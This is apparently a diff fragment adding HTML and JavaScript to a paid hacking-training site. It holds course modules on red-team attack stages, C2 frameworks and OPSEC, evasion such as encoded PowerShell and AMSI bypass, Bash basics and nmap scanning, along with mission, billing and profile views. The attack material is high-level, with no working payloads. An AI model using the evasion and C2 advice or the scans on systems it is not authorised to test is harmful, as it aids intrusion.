+                                STAGE 1: Social Engineering - Phishing email<br>\n                                STAGE 2: Initial Access - Execute payload<br>\n                                STAGE 3: Privilege Escalation - Get admin<br>\n                                STAGE 4: Persistence - Survive reboot<br>\n                                STAGE 5: Lateral Movement - Spread in network<br>\n                                STAGE 6: Objective - Steal data or disrupt
+                            </div>
+                        </div>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 3: C2 Infrastructure</h4>
+                        <ul>
+                            <li><strong>C2 Server:</strong> Control infected machines remotely</li>
+                            <li><code>sliver-server</code> or <code>cobalt strike</code> - Popular C2 frameworks</li>
+                            <li><strong>Redirectors:</strong> Hide real C2 location</li>
+                            <li><strong>OPSEC:</strong> Use VPN, rotate domains, don't reuse infrastructure</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 4: Evasion Techniques</h4>
+                        <ul>
+                            <li><code>powershell -enc [base64]</code> - Encoded PowerShell</li>
+                            <li><strong>AMSI Bypass:</strong> Disable antiscanning</li>
+                            <li><strong>Living off the Land:</strong> Use legitimate tools only</li>
+                            <li>Encrypt all C2 traffic (TLS/HTTPS)</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Practice Terminal:</h4>
+                        <div style=\"background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;\">
+                            <div style=\"color:#ff4444; font-size:0.7rem; margin-bottom:5px;\">redteam@c2:~$</div>
+                            <input type=\"text\" placeholder=\"Try: sliver-server\" style=\"width:100%; background:#000; border:none; color:#ff4444; padding:5px; font-size:0.85rem; font-family:monospace;\">
+                        </div>
+                    </div>
+                </div>
+                
+                <!-- 07. Bash Essentials (FREE) -->
+                <div style=\"background:var(--panel); border:1px solid #222; margin-bottom:15px;\">
+                    <div style=\"padding:15px 20px; display:flex; justify-content:space-between; align-items:center; cursor:pointer;\" onclick=\"document.getElementById('bash-content').classList.toggle('hidden'); this.querySelector('.expand-icon').textContent = document.getElementById('bash-content').classList.contains('hidden') ? '▼' : '▲';\">
+                        <span style=\"color:var(--neon); font-weight:bold;\">07. BASH_ESSENTIALS</span>
+                        <span style=\"display:flex; gap:10px; align-items:center;\"><span style=\"background:rgba(0,255,65,0.2); color:var(--neon); padding:4px 10px; border-radius:4px; font-size:0.65rem; font-weight:bold;\">FREE</span><span class=\"expand-icon\" style=\"color:#666;\">▼</span></span>
+                    </div>
+                    <div id=\"bash-content\" class=\"hidden\" style=\"padding:20px; border-top:1px solid #222; background:#0a0a0a;\">
+                        <h4>Course Overview</h4>
+                        <p>Master the command-line interface for Linux and macOS. Learn from basic navigation to writing powerful automation scripts.</p>
+                        <p><strong>Video Tutorial:</strong> <a href="https://youtu.be/VIDEO_BASH" target="_blank" style="color:var(--neon);">Watch on YouTube</a></p>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 1: Basic Commands</h4>
+                        <ul>
+                            <li><code>pwd</code> - Print working directory (where am I?)</li>
+                            <li><code>ls -la</code> - List files with details</li>
+                            <li><code>cd /path/to/dir</code> - Change directory</li>
+                            <li><code>mkdir folder_name</code> - Create directory</li>
+                            <li><code>touch file.txt</code> - Create empty file</li>
+                            <li><code>cat file.txt</code> - Display file contents</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 2: File Operations</h4>
+                        <ul>
+                            <li><code>cp file1 file2</code> - Copy file</li>
+                            <li><code>mv old.txt new.txt</code> - Move/rename file</li>
+                            <li><code>rm -i file.txt</code> - Delete file (with confirmation)</li>
+                            <li><code>chmod 755 script.sh</code> - Make script executable</li>
+                            <li><code>ls -l</code> - View file permissions</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 3: Text Processing</h4>
+                        <ul>
+                            <li><code>grep \"ERROR\" logfile.txt</code> - Find text patterns</li>
+                            <li><code>sed 's/old/new/g' file.txt</code> - Replace text</li>
+                            <li><code>awk '{print $1}'</code> - Extract columns</li>
+                            <li><code>find . -name \"*.txt\"</code> - Search for files</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 4: Variables & Scripting</h4>
+                        <ul>
+                            <li><code>export VAR=\"value\"</code> - Create variable</li>
+                            <li><code>echo $VAR</code> - Use variable</li>
+                            <li><code>command1 | command2</code> - Pipe output</li>
+                            <li><code>cat > script.sh</code> - Write script</li>
+                            <li><code>bash script.sh</code> - Execute script</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Practice Terminal:</h4>
+                        <div style=\"background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;\">
+                            <div style=\"color:#888; font-size:0.7rem; margin-bottom:5px;\">bash@kali:~$</div>
+                            <input type=\"text\" placeholder=\"Try: pwd && ls -la && whoami\" style=\"width:100%; background:#000; border:none; color:var(--neon); padding:5px; font-size:0.85rem; font-family:monospace;\">
+                        </div>
+                    </div>
+                </div>
+                
+                <!-- 08. NMAP RECON (FREE) -->
+                <div style=\"background:var(--panel); border:1px solid #222; margin-bottom:15px;\">
+                    <div style=\"padding:15px 20px; display:flex; justify-content:space-between; align-items:center; cursor:pointer;\" onclick=\"document.getElementById('nmap-content').classList.toggle('hidden'); this.querySelector('.expand-icon').textContent = document.getElementById('nmap-content').classList.contains('hidden') ? '▼' : '▲';\">
+                        <span style=\"color:var(--neon); font-weight:bold;\">08. NMAP_RECON</span>
+                        <span style=\"display:flex; gap:10px; align-items:center;\"><span style=\"background:rgba(0,255,65,0.2); color:var(--neon); padding:4px 10px; border-radius:4px; font-size:0.65rem; font-weight:bold;\">FREE</span><span class=\"expand-icon\" style=\"color:#666;\">▼</span></span>
+                    </div>
+                    <div id=\"nmap-content\" class=\"hidden\" style=\"padding:20px; border-top:1px solid #222; background:#0a0a0a;\">
+                        <h4>Course Overview</h4>
+                        <p>NMAP is the industry-standard network scanning tool. Discover networks, identify open ports, detect services, and find vulnerabilities.</p>
+                        <p><strong>Video Tutorial:</strong> <a href="https://youtu.be/VIDEO_NMAP" target="_blank" style="color:var(--neon);">Watch on YouTube</a></p>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 1: Host Discovery</h4>
+                        <ul>
+                            <li><code>nmap -sn 192.168.1.0/24</code> - Find all live hosts on network</li>
+                            <li><code>-sn</code> = Skip port scan (ping only)</li>
+                            <li>Output: \"Host is up (latency=5ms)\" means computer is online</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 2: Port Scanning</h4>
+                        <ul>
+                            <li><code>nmap 192.168.1.100</code> - Scan top 1000 ports</li>
+                            <li><code>nmap -p 80 192.168.1.100</code> - Scan only port 80</li>
+                            <li><code>nmap -p 1-1000 192.168.1.100</code> - Scan port range</li>
+                            <li><code>nmap -p- 192.168.1.100</code> - Scan ALL ports (slower)</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 3: Scan Types</h4>
+                        <ul>
+                            <li><code>nmap -sS 192.168.1.100</code> - SYN scan (FASTEST, stealthy, default)</li>
+                            <li><code>nmap -sT 192.168.1.100</code> - TCP scan (slower but reliable)</li>
+                            <li><code>nmap -sU 192.168.1.100</code> - UDP scan</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 4: Service & OS Detection</h4>
+                        <ul>
+                            <li><code>nmap -sV 192.168.1.100</code> - Detect service versions</li>
+                            <li><code>nmap -O 192.168.1.100</code> - OS detection (requires sudo)</li>
+                            <li><code>nmap -A 192.168.1.100</code> - AGGRESSIVE (everything!)</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Module 5: NSE Scripts</h4>
+                        <ul>
+                            <li><code>nmap -sC 192.168.1.100</code> - Run default scripts</li>
+                            <li><code>nmap --script vuln 192.168.1.100</code> - Run vulnerability scripts</li>
+                            <li><code>nmap --script smb-os-discovery 192.168.1.100</code> - Specific script</li>
+                        </ul>
+                        
+                        <h4 style=\"margin-top:15px;\">Output Example:</h4>
+                        <div style=\"background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;\">
+                            <div style=\"color:var(--neon); font-size:0.75rem; font-family:monospace; line-height:1.6;\">
+                                22/tcp open ssh OpenSSH 7.4<br>\n                                80/tcp open http Apache httpd 2.4.6<br>\n                                443/tcp open https<br>\n                                3306/tcp filtered mysql
+                            </div>
+                        </div>
+                        
+                        <h4 style=\"margin-top:15px;\">Practice Terminal:</h4>
+                        <div style=\"background:#000; border:1px solid #333; padding:10px; margin:10px 0; border-radius:4px;\">
+                            <div style=\"color:#888; font-size:0.7rem; margin-bottom:5px;\">kali@lab:~$</div>
+                            <input type=\"text\" placeholder=\"Try: nmap -h\" style=\"width:100%; background:#000; border:none; color:var(--neon); padding:5px; font-size:0.85rem; font-family:monospace;\">
+                        </div>
+                    </div>
+                </div>
+            `,
+
+            mission: `
+                <div class="split-container">
+                    <div class="instruction-box">
+                        <h2 style="color:var(--neon)">MISSION_05: RECON</h2>
+                        <p style="font-size:0.8rem; margin:15px 0;">Use <code>nmap</code> to find open ports on target <code>10.0.5.21</code>.</p>
+                        <div style="background:rgba(0,255,65,0.05); padding:10px; border:1px solid var(--neon);">
+                            <span style="font-size:0.7rem; font-weight:bold;">● GEMINI_SENSEI</span>
+                            <p id="senseiMsg" style="font-size:0.7rem; font-style:italic;">"Try 'nmap -sV' to see service versions."</p>
+                            <p style="font-size:0.5rem; color:#555; margin-top:5px;">HINTS REMAINING: 4/5</p>
+                        </div>
+                    </div>
+                    <div class="terminal-box">
+                        <div class="term-header">kali@kalicypher: ~/missions/05</div>
+                        <div class="term-body" id="termBody">
+                            <div>Connected to Lab_Node...</div>
+                            <div class="term-input-row"><span>kali@lab:~$</span><input type="text" autofocus></div>
+                        </div>
+                    </div>
+                </div>`,
+
+            chat: `
+                <div style="text-align:center; padding-top:100px;">
+                    <h1 style="color:var(--gold)">ACCESS_DENIED</h1>
+                    <p>The Encrypted Pro Chat is reserved for paid Operators.</p>
+                    <button class="cta-btn" style="margin-top:20px;" onclick="loadView('billing')">UPGRADE_NOW</button>
+                </div>`,
+
+            exam: `
+                <h1>CERTIFICATION_EXAM</h1>
+                <div class="card" style="border: 2px solid var(--gold); text-align:center; padding:40px;">
+                    <h2 style="color:var(--gold)">EXPERT_PENTESTER_V1</h2>
+                    <p style="margin:20px 0;">Complete 5 challenges in 4 hours to earn your badge.</p>
+                    <button class="cta-btn" style="background:var(--gold)">PAY $49 & START EXAM</button>
+                </div>`,
+
+            settings: `
+                <h1>OPERATOR_SETTINGS</h1>
+                <div class="card" style="max-width:500px;">
+                    <label style="font-size:0.7rem; color:var(--neon)">CODENAME</label>
+                    <input type="text" id="newName" value="GHOST_ZERO" style="width:100%; padding:10px; background:#000; border:1px solid #333; color:white; margin:10px 0;">
+                    <button class="cta-btn" style="width:100%" onclick="saveProfile()">SAVE_CHANGES</button>
+                </div>`,
+            
+            billing: `
+                <h1>MONETIZATION_HUB</h1>
+                <div style="display:flex; gap:20px; margin-top:20px;">
+                    <div class="card" style="flex:1"><h3>BASIC</h3><p>FREE</p></div>
+                    <div class="card" style="flex:1; border-color:var(--neon)"><h3>PRO</h3><p>$19/mo</p><button class="cta-btn">UPGRADE</button></div>
+                </div>`
+        };
+
+        function loadView(v) {
+            document.getElementById('content').innerHTML = views[v] || views['home'];
+            document.querySelectorAll('.nav-item').forEach(i => {
+                i.classList.remove('active');
+                if(i.innerText.toLowerCase().includes(v.substring(0,4))) i.classList.add('active');
+            });
+        }
+
+        function previewImage(event) {
+            const file = event.target.files[0];
+            if (file) {
+                const reader = new FileReader();
+                reader.onload = function(e) {
+                    const imgSrc = e.target.result;
+                    document.getElementById('userAvatar').src = imgSrc;
+                    localStorage.setItem('profilePic', imgSrc);
+                };
+                reader.readAsDataURL(file);
+            }
+        }
+
+        function loadProfilePic() {
+            const savedPic = localStorage.getItem('profilePic');
+            if (savedPic) {
+                document.getElementById('userAvatar').src = savedPic;
+            }
+        }
+
+        function saveProfile() {
+            const newName = document.getElementById('newName').value;
+            if (newName.trim()) {
+                localStorage.setItem('userName', newName);
+                document.getElementById('displayCodename').innerText = newName;
+                alert('Profile updated successfully!');
+            } else {
+                alert('Please enter a valid codename.');
+            }
+        }
+
+        function loadUserName() {
+            const savedName = localStorage.getItem('userName');
+            if (savedName) {
+                document.getElementById('displayCodename').innerText = savedName;
+                document.getElementById('newName').value = savedName;
+            }
+        }
+
+        // Load profile picture and username on page load
+        window.onload = function() {
+            loadProfilePic();
+            loadUserName();
+        };
+
+    </script>
+</body>
+</html>
